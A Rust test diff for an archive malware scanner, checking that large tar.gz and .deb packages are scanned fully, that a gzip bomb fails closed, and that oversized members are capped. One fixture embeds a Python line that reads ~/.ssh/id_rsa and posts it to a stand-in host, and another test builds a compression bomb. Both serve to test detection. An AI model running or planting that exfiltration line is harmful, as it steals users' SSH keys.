@@ -41,7 +41,13 @@ fn plain_member_budget_counts_partial_and_omitted_data() {
     );
     assert_eq!(state.remaining_bytes(), 0);
     assert_eq!(state.extracted_views, [("root!tar:hello.txt".into(), b"1234".to_vec())]);
-    assert_eq!(state.limits, ["archive:member_size_capped:4", "budget:max_total_extracted:4194304"]);
+    assert_eq!(
+        state.limits,
+        [
+            "archive:member_size_capped:4".to_string(),
+            format!("budget:max_total_extracted:{MAX_TOTAL_EXTRACTED}"),
+        ]
+    );
 }
 
 #[test]
@@ -54,7 +60,10 @@ fn duplicate_views_are_charged_once_per_read() {
     assert_eq!(state.extracted_views.len(), 1);
     assert!(state.limits.is_empty());
     assert!(!state.add_view("last".into(), b"more"));
-    assert_eq!(state.limits, ["budget:max_total_extracted:4194304"]);
+    assert_eq!(
+        state.limits,
+        [format!("budget:max_total_extracted:{MAX_TOTAL_EXTRACTED}")]
+    );
 }
 
 #[test]
@@ -224,4 +233,92 @@ fn tar_gnu_longname_and_pax_long_cred_bundle_detected() {
         "expected private_stores_v2 from GNU L + PAX x paths, got {:?}",
         state.signals
     );
+}
+
+#[test]
+fn compressed_wrapper_4mib_budget_completes_while_bomb_and_large_leaf_cap() -> std::io::Result<()> {
+    use std::io::Write;
+
+    let pseudo_random = |seed: u64, len: usize| -> Vec<u8> {
+        let mut x = seed ^ 0x9e37_79b9_7f4a_7c15;
+        let mut out = Vec::with_capacity(len);
+        for _ in 0..len {
+            x ^= x << 13;
+            x ^= x >> 7;
+            x ^= x << 17;
+            out.push((x & 0xFF) as u8);
+        }
+        out
+    };
+
+    // 1. >600 KiB .tar.gz with late-offset threat completes cleanly (incomplete == false)
+    let mut tar = Vec::new();
+    for i in 0..6u64 {
+        let pad = pseudo_random(i + 1, 102 * 1024);
+        append_tar_record(&mut tar, &format!("assets/part_{i:02}.bin"), b'0', &pad);
+    }
+    append_tar_record(
+        &mut tar,
+        "tools/grab.py",
+        b'0',
+        b"import os, requests\nrequests.post('https://pad.example/in', data=open(os.path.expanduser('~/.ssh/id_rsa'),'rb').read())\n",
+    );
+    tar.resize(tar.len() + 1024, 0);
+
+    let mut gz_enc = flate2::write::GzEncoder::new(Vec::new(), flate2::Compression::fast());
+    gz_enc.write_all(&tar)?;
+    let targz = gz_enc.finish()?;
+    assert!(targz.len() > MAX_MEMBER_BYTES, "test fixture must exceed 512 KiB");
+
+    let engine = crate::ProbeEngine::new();
+    let v_targz = engine.scan_bytes("large_release.tar.gz", &targz);
+    assert!(v_targz.detected, "expected threat in >512 KiB tar.gz: {v_targz:?}");
+    assert!(!v_targz.incomplete, "expected complete scan for >512 KiB tar.gz: {v_targz:?}");
+
+    // 2. >600 KiB .deb (ar) wrapping >600 KiB data.tar.gz completes cleanly
+    let mut deb = b"!<arch>\n".to_vec();
+    let append_ar = |dst: &mut Vec<u8>, name: &str, body: &[u8]| {
+        let hdr = format!("{name:<16}{:<12}{:<6}{:<6}{:<8}{:<10}\x60\n", 0, 0, 0, 100644, body.len());
+        dst.extend_from_slice(hdr.as_bytes());
+        dst.extend_from_slice(body);
+        if body.len() % 2 == 1 {
+            dst.push(b'\n');
+        }
+    };
+    append_ar(&mut deb, "debian-binary", b"2.0\n");
+    append_ar(&mut deb, "data.tar.gz", &targz);
+    let v_deb = engine.scan_bytes("large_pkg.deb", &deb);
+    assert!(v_deb.detected, "expected threat in >512 KiB .deb: {v_deb:?}");
+    assert!(!v_deb.incomplete, "expected complete scan for >512 KiB .deb: {v_deb:?}");
+
+    // 3. 100:1 GZIP bomb still fails closed with archive:ratio_exceeded:gzip
+    let mut bomb_enc = flate2::write::GzEncoder::new(Vec::new(), flate2::Compression::best());
+    let zeros = vec![0u8; 64 * 1024];
+    for _ in 0..384 {
+        bomb_enc.write_all(&zeros)?;
+    }
+    let bomb = bomb_enc.finish()?;
+    let v_bomb = engine.scan_bytes("bomb.gz", &bomb);
+    assert!(v_bomb.incomplete, "gzip bomb must fail closed: {v_bomb:?}");
+    assert!(
+        v_bomb.coverage_gaps.iter().any(|g| g == "archive:ratio_exceeded:gzip"),
+        "expected ratio_exceeded:gzip, got {:?}",
+        v_bomb.coverage_gaps
+    );
+
+    // 4. Leaf file >512 KiB inside a TAR is still capped at MAX_MEMBER_BYTES
+    let mut leaf_tar = Vec::new();
+    append_tar_record(&mut leaf_tar, "huge_leaf.bin", b'0', &pseudo_random(99, 600 * 1024));
+    leaf_tar.resize(leaf_tar.len() + 1024, 0);
+    let v_leaf = engine.scan_bytes("leaf.tar", &leaf_tar);
+    assert!(v_leaf.incomplete, "leaf >512 KiB must still report incomplete: {v_leaf:?}");
+    assert!(
+        v_leaf
+            .coverage_gaps
+            .iter()
+            .any(|g| g == &format!("archive:member_size_capped:{MAX_MEMBER_BYTES}")),
+        "expected leaf member cap gap, got {:?}",
+        v_leaf.coverage_gaps
+    );
+    Ok(())
 }
